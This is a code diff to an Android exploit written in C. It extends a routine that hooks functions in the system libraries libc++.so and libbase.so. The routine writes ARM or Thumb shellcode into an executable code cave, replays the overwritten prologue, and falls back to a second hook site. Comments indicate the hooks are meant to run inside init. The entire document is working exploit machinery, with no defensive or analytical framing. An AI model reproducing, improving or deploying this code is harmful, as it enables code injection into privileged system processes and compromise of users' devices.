@@ -448,8 +448,26 @@ struct HookShell {
 };
 
 static int patch_hook(const char *lib, const char *sym,
-                      const struct HookShell *shell,
+                      const struct HookShell *shells, int nshells,
                       struct PatchRestore *restore) {
+    /* The cave must hold the biggest blob; the exact blob is chosen after
+     * find_hook_target reports the hook site's instruction-set state. */
+    size_t max_len = 0;
+    for (int i = 0; i < nshells; i++)
+        if (shells[i].len > max_len) max_len = shells[i].len;
+    size_t max_padded = (max_len + 15u) & ~(size_t)15u;
+
+    uint64_t hook_off, shell_off; uint32_t first_insn; int is_thumb = 0;
+    printf("Finding symbol offsets for %s:\n", lib);
+    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn,
+                         max_padded, &is_thumb)) {
+        printf("failed to find offsets for %s\n", lib); return 1;
+    }
+    const struct HookShell *shell = &shells[nshells > 1 ? (is_thumb ? 1 : 0) : 0];
+#if defined(__aarch64__)
+    (void)is_thumb;
+#endif
+
     uint32_t start_delta = (uint32_t)(shell->start - shell->data);
 
     size_t padded; char *buf = pad16(shell->data, shell->len, &padded);
@@ -458,13 +476,6 @@ static int patch_hook(const char *lib, const char *sym,
     if (padded > sizeof(restore->shell_orig)) {
         printf("shellcode too large to save (%zu)\n", padded);
         free(buf); return -1;
-    }
-
-    uint64_t hook_off, shell_off; uint32_t first_insn; int is_thumb = 0;
-    printf("Finding symbol offsets for %s:\n", lib);
-    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn,
-                         padded, &is_thumb)) {
-        printf("failed to find offsets for %s\n", lib); free(buf); return 1;
     }
     printf("Found: hook=0x%llx shellcode=0x%llx len=%u%s\n",
            (unsigned long long)hook_off, (unsigned long long)shell_off,
@@ -506,7 +517,8 @@ static int patch_hook(const char *lib, const char *sym,
     }
     /* The last 4 bytes of the blob become the jump back to hook_off+4 —
      * the instruction after the branch we replaced the prologue with.
-     * Thumb pads a 16-bit original prologue with 0xBF00 nops first. */
+     * For a 16-bit Thumb prologue the window copy above already replays
+     * the halfword the branch destroyed. */
     uint32_t jmpback;
 #if defined(__aarch64__)
     jmpback = 0x14000000u |
@@ -533,14 +545,19 @@ static int patch_hook(const char *lib, const char *sym,
 #if defined(__aarch64__)
     *(uint32_t *)&buf[shell->first_inst_copy - shell->data] = first_insn;
 #else
-    if (is_thumb && (first_insn & 0xF800u) < 0xE800u) {
-        /* 16-bit Thumb encoding: copy 2 bytes, pad the slot with NOPs so the
-         * 4-byte jmpback that follows stays 4-byte aligned. */
-        *(uint16_t *)&buf[shell->first_inst_copy - shell->data] = (uint16_t)first_insn;
-        *(uint16_t *)&buf[shell->first_inst_copy - shell->data + 2] = 0xBF00u;
-    } else {
-        *(uint32_t *)&buf[shell->first_inst_copy - shell->data] = first_insn;
+    /* Thumb: first_insn is the full 4-byte window at the hook site. When the
+     * prologue is a 16-bit encoding, the 4-byte B.W also destroys the NEXT
+     * halfword, so the blob replays the whole window verbatim before the
+     * jmpback to hook_off+4. If that next halfword starts a 32-bit encoding
+     * it cannot fit in the window - abandon this site and let the caller
+     * try the next hook candidate. */
+    if (is_thumb && (first_insn & 0xF800u) < 0xE800u &&
+        ((first_insn >> 16) & 0xF800u) >= 0xE800u) {
+        printf("%s: 16-bit prologue followed by a 32-bit insn - site unusable\n",
+               lib);
+        free(buf); return 1;
     }
+    *(uint32_t *)&buf[shell->first_inst_copy - shell->data] = first_insn;
 #endif
 
     uint64_t aligned = hook_off & ~(uint64_t)15;
@@ -691,14 +708,17 @@ static int exploit(void) {
     }};
 #else
     /* Both states, ARM first: find_hook_target reports the hook symbol's
-     * Thumb bit and patch_hook only branches to a blob in the matching
-     * state. blob selection happens inside patch_hook via is_thumb. */
+     * Thumb bit (st_value bit 0) and patch_hook branches to the blob in
+     * the matching state. Grass-class pure-32-bit devices expose both hook
+     * symbols as Thumb functions. */
     const struct HookShell shells[] = {{
         libcxx_arm_data, libcxx_arm_len, libcxx_arm_start,
         libcxx_arm_first_inst_copy,
+    }, {
+        libcxx_thumb_data, libcxx_thumb_len, libcxx_thumb_start,
+        libcxx_thumb_first_inst_copy,
     }};
 #endif
-    const struct HookShell *shell = &shells[0];
 
     int hook_rc = patch_hook(
 #if defined(__aarch64__)
@@ -707,7 +727,7 @@ static int exploit(void) {
         "/system/lib/libc++.so",
 #endif
         "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
-        shell, &g_libcxx_r);
+        shells, (int)(sizeof(shells) / sizeof(shells[0])), &g_libcxx_r);
     /* Target selection returns 1 before writing. libbase's logging destructor
      * also runs when init reaps an orphan, and may have more executable slack. */
     if (hook_rc == 1)
@@ -718,7 +738,7 @@ static int exploit(void) {
             "/system/lib/libbase.so",
 #endif
             "_ZN7android4base10LogMessageD1Ev",
-            shell, &g_libcxx_r);
+            shells, (int)(sizeof(shells) / sizeof(shells[0])), &g_libcxx_r);
     if (hook_rc) goto done;
 
     rc = 2;
